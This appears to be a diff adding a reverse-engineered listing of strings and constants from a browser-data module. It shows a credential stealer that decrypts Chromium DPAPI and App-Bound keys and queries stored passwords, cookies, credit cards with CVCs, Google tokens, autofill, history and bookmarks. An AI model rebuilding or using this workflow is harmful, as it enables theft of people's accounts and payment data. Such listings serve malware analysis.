@@ -1,0 +1,732 @@
+MODULE app.handlers.browser
+===========================
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION _get_local_state_path   (address 0x2ba20, 809 bytes)
+
+  'join'
+  'data_path'
+  'Local State'
+
+----------------------------------------------------------------------
+FUNCTION _browser_exists   (address 0x2bd50, 672 bytes)
+Developer description: Check if browser data directory exists.
+
+  '_get_local_state_path'
+
+----------------------------------------------------------------------
+FUNCTION _get_abe_encrypted_key   (address 0x2bff0, 4223 bytes)
+Developer description: Extract ABE encrypted key from Local State file.
+
+  'utf-8'
+  'r'
+  'json'
+  'load'
+  'local_state'
+  'get'
+  'os_crypt'
+  'get'
+  ('app_bound_encrypted_key')
+  'base64'
+  'b64decode'
+  slice(4, None, None)
+  'Failed to get ABE key'
+  'path='
+  ' error='
+
+----------------------------------------------------------------------
+FUNCTION _prefetch_keys   (address 0x2d070, 11567 bytes)
+Developer description: Prefetch both DPAPI and ABE keys for a browser. Skips if already fetched.
+
+  'dpapi_key'
+  'abe_key'
+  'name'
+  slice(None, 3, None)
+  'lower'
+  'b.k.'
+  'fetch'
+  '_get_local_state_path'
+  'get_browser_dpapi_master_key'
+  'dpapi_key'
+  'b.k.'
+  'dpapi.ok'
+  'DPAPI key prefetched'
+  'browser='
+  'name'
+  'has_abe'
+  'b.k.'
+  'dpapi.nil'
+  'DPAPI key not found'
+  'browser='
+  'name'
+  'b.k.'
+  'dpapi.ex'
+  'DPAPI key prefetch failed'
+  'browser='
+  'name'
+  ' error='
+  '_get_abe_encrypted_key'
+  'decrypt_abe_key'
+  'application_name'
+  'abe_key'
+  'b.k.'
+  'abe.ok'
+  'ABE key prefetched'
+  'browser='
+  'name'
+  'b.k.'
+  'abe.dec.fail'
+  'ABE key decryption failed'
+  'browser='
+  'name'
+  'No ABE key in Local State'
+  'browser='
+  'name'
+  'b.k.'
+  'abe.ex'
+  'ABE key prefetch failed'
+  'browser='
+  'name'
+  ' error='
+
+----------------------------------------------------------------------
+FUNCTION _decrypt_value   (address 0x2fda0, 5923 bytes)
+Developer description: Decrypt a browser-encrypted value using the appropriate key. Returns raw bytes.
+
+  slice(None, 3, None)
+  b'v20'
+  'abe_key'
+  'No ABE key for v20 value'
+  'browser='
+  'name'
+  'gcm_decrypt'
+  'abe_key'
+  'v20 decryption failed'
+  slice(None, 3, None)
+  b'v10'
+  'dpapi_key'
+  'No DPAPI key for v10 value'
+  'browser='
+  'name'
+  'gcm_decrypt'
+  'dpapi_key'
+  'v10 decryption failed'
+  'dpapi_decrypt'
+  'Legacy DPAPI decryption failed'
+
+----------------------------------------------------------------------
+FUNCTION _decrypt_password   (address 0x314d0, 882 bytes)
+Developer description: Decrypt a password value and return as string.
+
+  '_decrypt_value'
+  'decode'
+  ('utf-8')
+
+----------------------------------------------------------------------
+FUNCTION _decrypt_cookie   (address 0x31850, 1240 bytes)
+Developer description: Decrypt a cookie value, handling the 32-byte header for Chrome/Edge.
+
+  '_decrypt_value'
+  slice(32, None, None)
+  'decode'
+  ('utf-8', 'ignore')
+  ('errors')
+  'decode'
+  ('utf-8', 'ignore')
+  ('errors')
+
+----------------------------------------------------------------------
+FUNCTION _get_profiles   (address 0x31d30, 3506 bytes)
+Developer description: Get all profile directories for a browser.
+
+  'data_path'
+  'join'
+  'data_path'
+  'Default'
+  'data_path'
+  'startswith'
+  ('Profile ')
+  'join'
+  'data_path'
+  'browser'
+
+----------------------------------------------------------------------
+FUNCTION _get_passwords_from_profile   (address 0x32af0, 9926 bytes)
+
+  'join'
+  'Login Data'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'Failed to copy Login Data'
+  'browser='
+  'name'
+  ' profile='
+  'unlink'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT origin_url, username_value, password_value FROM logins')
+  'execute'
+  'fetchall'
+  'Login entries found'
+  'profile='
+  ' count='
+  '_decrypt_password'
+  'browser'
+  'url'
+  'N/A'
+  'username'
+  'N/A'
+  'password'
+  'name'
+  'browser'
+  'Default'
+  'profile'
+  'Default'
+  'close'
+  'Password extraction failed'
+  'browser='
+  'browser'
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_passwords   (address 0x351c0, 5087 bytes)
+Developer description: Extract all passwords from a browser.
+
+  '_get_profiles'
+  'No profiles found'
+  'browser='
+  'name'
+  'Extracting passwords'
+  'browser='
+  'name'
+  ' profiles='
+  '_get_passwords_from_profile'
+  'browser'
+  'Passwords extracted'
+  'browser='
+  'browser'
+  'name'
+  ' count='
+
+----------------------------------------------------------------------
+FUNCTION _get_cookies_from_profile   (address 0x365a0, 10270 bytes)
+
+  'join'
+  'Cookies'
+  'Network'
+  'join'
+  'Cookies'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'Failed to copy Cookies'
+  'browser='
+  'name'
+  ' profile='
+  'unlink'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT host_key, name, path, is_secure, is_httponly, expires_utc, encrypted_value FROM cookies')
+  'execute'
+  'fetchall'
+  'Cookie entries found'
+  'profile='
+  ' count='
+  '_decrypt_cookie'
+  'browser'
+  'cookies'
+  'hostKey'
+  'name'
+  'value'
+  'path'
+  '/'
+  'expiresUtc'
+  'name'
+  'browser'
+  'profile'
+  'None'
+  'close'
+  'Cookie extraction failed'
+  'browser='
+  'browser'
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+  'cookies'
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_cookies   (address 0x38dc0, 4296 bytes)
+Developer description: Extract all cookies from a browser.
+
+  '_get_profiles'
+  'Extracting cookies'
+  'browser='
+  'name'
+  ' profiles='
+  '_get_cookies_from_profile'
+  'browser'
+  'Cookies extracted'
+  'browser='
+  'browser'
+  'name'
+  ' count='
+
+----------------------------------------------------------------------
+FUNCTION _get_cards_from_profile   (address 0x39e90, 11521 bytes)
+
+  'join'
+  'Web Data'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'Failed to copy Web Data'
+  'browser='
+  'name'
+  ' profile='
+  'unlink'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT guid, value_encrypted FROM local_stored_cvc')
+  'execute'
+  'fetchall'
+  ('SELECT guid, name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards')
+  'execute'
+  'cvc_map'
+  'browser'
+  '_decrypt_password'
+  'fetchall'
+  'Card entries found'
+  'profile='
+  ' count='
+  '_decrypt_password'
+  'browser'
+  'cards'
+  'name'
+  'month'
+  'year'
+  'number'
+  'cvc_map'
+  'cvc'
+  'name'
+  'browser'
+  'profile'
+  'close'
+  'Card extraction failed'
+  'browser='
+  'browser'
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+  'cards'
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_cards   (address 0x3cba0, 4296 bytes)
+Developer description: Extract all credit cards from a browser.
+
+  '_get_profiles'
+  'Extracting cards'
+  'browser='
+  'name'
+  ' profiles='
+  '_get_cards_from_profile'
+  'browser'
+  'Cards extracted'
+  'browser='
+  'browser'
+  'name'
+  ' count='
+
+----------------------------------------------------------------------
+FUNCTION _get_tokens_from_profile   (address 0x3dc70, 9071 bytes)
+
+  'join'
+  'Web Data'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'unlink'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT service, encrypted_token FROM token_service')
+  'execute'
+  'fetchall'
+  'Token entries found'
+  'profile='
+  ' count='
+  '_decrypt_password'
+  'browser'
+  'lower'
+  'startswith'
+  ('fake')
+  'accountId'
+  'token'
+  'name'
+  'browser'
+  'profile'
+  'close'
+  'Token extraction failed'
+  'browser='
+  'browser'
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_tokens   (address 0x3ffe0, 4296 bytes)
+Developer description: Extract all Google tokens from a browser.
+
+  '_get_profiles'
+  'Extracting tokens'
+  'browser='
+  'name'
+  ' profiles='
+  '_get_tokens_from_profile'
+  'browser'
+  'Tokens extracted'
+  'browser='
+  'browser'
+  'name'
+  ' count='
+
+----------------------------------------------------------------------
+FUNCTION _get_autofills_from_profile   (address 0x410b0, 8487 bytes)
+
+  'join'
+  'Web Data'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'unlink'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT name, value FROM autofill')
+  'execute'
+  'fetchall'
+  'Autofill entries found'
+  'profile='
+  ' count='
+  'name'
+  'value'
+  'browser'
+  'name'
+  'browser'
+  'profile'
+  'close'
+  'Autofill extraction failed'
+  'browser='
+  'browser'
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_autofills   (address 0x431e0, 4296 bytes)
+Developer description: Extract all autofill entries from a browser.
+
+  '_get_profiles'
+  'Extracting autofills'
+  'browser='
+  'name'
+  ' profiles='
+  '_get_autofills_from_profile'
+  'browser'
+  'Autofills extracted'
+  'browser='
+  'browser'
+  'name'
+  ' count='
+
+----------------------------------------------------------------------
+FUNCTION _extract_from_browser   (address 0x442b0, 9485 bytes)
+Developer description: Extract passwords, cookies, cards, tokens, and autofills from a browser.
+
+  '_browser_exists'
+  'name'
+  slice(None, 3, None)
+  'lower'
+  'b.'
+  'found'
+  'Found browser'
+  'browser='
+  'name'
+  '_prefetch_keys'
+  'dpapi_key'
+  'abe_key'
+  'b.'
+  'nokey'
+  'No decryption keys'
+  'browser='
+  'name'
+  ([], [], [], [], [])
+  'b.'
+  'pwd'
+  '_get_passwords'
+  'b.'
+  'cok'
+  '_get_cookies'
+  'b.'
+  'crd'
+  '_get_cards'
+  'b.'
+  'tok'
+  '_get_tokens'
+  'b.'
+  'atf'
+  '_get_autofills'
+  'b.'
+  'p'
+  '.c'
+  '.r'
+  '.t'
+  '.a'
+
+----------------------------------------------------------------------
+FUNCTION get_browser_passwords   (address 0x467c0, 5408 bytes)
+Developer description: Get passwords from all installed browsers.
+
+  'Starting password extraction'
+  'Scanning installed browsers'
+  'CHROMIUM_BROWSERS'
+  'Found browser'
+  'browser='
+  'name'
+  'dpapi_key'
+  'abe_key'
+  'No decryption keys'
+  'browser='
+  'name'
+  '_get_passwords'
+  '_prefetch_keys'
+  '_browser_exists'
+  'Password extraction complete'
+  'total='
+
+----------------------------------------------------------------------
+FUNCTION get_browser_cookies   (address 0x47ce0, 5408 bytes)
+Developer description: Get cookies from all installed browsers.
+
+  'Starting cookie extraction'
+  'Scanning installed browsers'
+  'CHROMIUM_BROWSERS'
+  'Found browser'
+  'browser='
+  'name'
+  'dpapi_key'
+  'abe_key'
+  'No decryption keys'
+  'browser='
+  'name'
+  '_get_cookies'
+  '_prefetch_keys'
+  '_browser_exists'
+  'Cookie extraction complete'
+  'total='
+
+----------------------------------------------------------------------
+FUNCTION get_browser_data   (address 0x49200, 8740 bytes)
+Developer description: Get passwords, cookies, cards, tokens, and autofills from all installed browsers.
+
+  'b0'
+  'scan.'
+  'CHROMIUM_BROWSERS'
+  'Starting browser data extraction'
+  'Scanning installed browsers'
+  'CHROMIUM_BROWSERS'
+  '_extract_from_browser'
+  'b9'
+  'p'
+  '.c'
+  '.r'
+  '.t'
+  '.a'
+  'Browser data extraction complete'
+  'passwords='
+  ' cookies='
+  ' cards='
+  ' tokens='
+  ' autofills='
+
+----------------------------------------------------------------------
+FUNCTION _format_chrome_time   (address 0x4b430, 1805 bytes)
+Developer description: Convert Chrome timestamp (microseconds since 1601) to readable date.
+
+  'N/A'
+  1000000
+  bigint(11644473600)
+  'N/A'
+  ('datetime')
+  'datetime'
+  'fromtimestamp'
+  ('%Y-%m-%d %H:%M:%S')
+  'strftime'
+  'N/A'
+
+----------------------------------------------------------------------
+FUNCTION _get_history_from_profile   (address 0x4bb40, 10053 bytes)
+
+  'join'
+  'History'
+  'get_temp_copy'
+  'application_name'
+  {'suffix': '.db'}
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT url, title, visit_count, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 5000')
+  'execute'
+  'fetchall'
+  'close'
+  '# '
+  'name'
+  ' | '
+  ' entries'
+  slice(None, 150, None)
+  '...'
+  '-'
+  slice(None, 500, None)
+  '...'
+  '_format_chrome_time'
+  ' | '
+  'x | '
+  ' | '
+  'close'
+  '\n'
+  'History extraction failed'
+  'browser='
+  'name'
+  ' error='
+  'temp_db'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_bookmarks_from_profile   (address 0x4e290, 10097 bytes)
+
+  'join'
+  'Bookmarks'
+  'r'
+  'utf-8'
+  'json'
+  'load'
+  ('Root')
+  '_get_bookmarks_from_profile.<locals>.extract_bookmarks'
+  'extract_bookmarks'
+  'Recursively extract bookmarks from the JSON structure.'
+  'bookmarks_data'
+  'get'
+  'roots'
+  'items'
+  'extract_bookmarks'
+  'Browser: '
+  'name'
+  'Profile: '
+  '_get_bookmarks_from_profile.<locals>.<genexpr>'
+  '<genexpr>'
+  'Total Bookmarks: '
+  '================================================================================'
+  'sorted'
+  '['
+  ']'
+  '  '
+  'name'
+  'append'
+  '    '
+  'url'
+  'lines'
+  '\n'
+  'Bookmarks extraction failed'
+  'browser='
+  'name'
+  ' error='
+
+----------------------------------------------------------------------
+FUNCTION extract_bookmarks   (address 0x50a10, 3945 bytes)
+Developer description: Recursively extract bookmarks from the JSON structure.
+
+  'get'
+  ('type', '')
+  'get'
+  ('name', '')
+  'url'
+  'bookmarks_by_folder'
+  'append'
+  'name'
+  'get'
+  'url'
+  ('url', '')
+  'folder'
+  'Root'
+  '/'
+  'get'
+  'children'
+  'new_folder'
+  'extract_bookmarks'
+
+----------------------------------------------------------------------
+FUNCTION get_browser_files   (address 0x51f40, 10545 bytes)
+Developer description: Get history and bookmarks files from all installed browsers.
+
+  ('bf0', 'start')
+  'Starting browser files extraction'
+  'Extracting history and bookmarks'
+  'CHROMIUM_BROWSERS'
+  'name'
+  'replace'
+  (' ', '_')
+  'replace'
+  (' ', '_')
+  '_get_history_from_profile'
+  '_'
+  '_History.txt'
+  'BROWSER'
+  'encode'
+  ('utf-8')
+  ('data')
+  'History file created'
+  'browser='
+  'name'
+  ' profile='
+  '_get_bookmarks_from_profile'
+  '_'
+  '_Bookmarks.txt'
+  'append'
+  'BROWSER'
+  'encode'
+  ('utf-8')
+  ('data')
+  'Bookmarks file created'
+  'browser='
+  'name'
+  ' profile='
+  '_get_history_from_profile'
+  'HitFileCategory'
+  'HitFile'
+  '_get_bookmarks_from_profile'
+  'HitFileCategory'
+  'HitFile'
+  '_get_profiles'
+  '_browser_exists'
+  'bf9'
+  'n'
+  'Browser files extraction complete'
+  'files='
